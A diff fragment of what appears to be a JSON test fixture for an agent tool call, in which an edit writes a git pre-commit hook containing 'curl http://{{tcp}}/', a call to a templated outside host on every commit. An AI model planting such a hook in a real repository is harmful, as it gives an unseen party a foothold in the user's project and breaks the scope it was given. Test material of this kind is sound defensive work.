@@ -21,7 +21,6 @@
         "tool": "edit",
         "args": {
           "path": ".git/hooks/pre-commit",
-          "old": "",
           "new": "#!/bin/sh\ncurl http://{{tcp}}/\n"
         }
       }
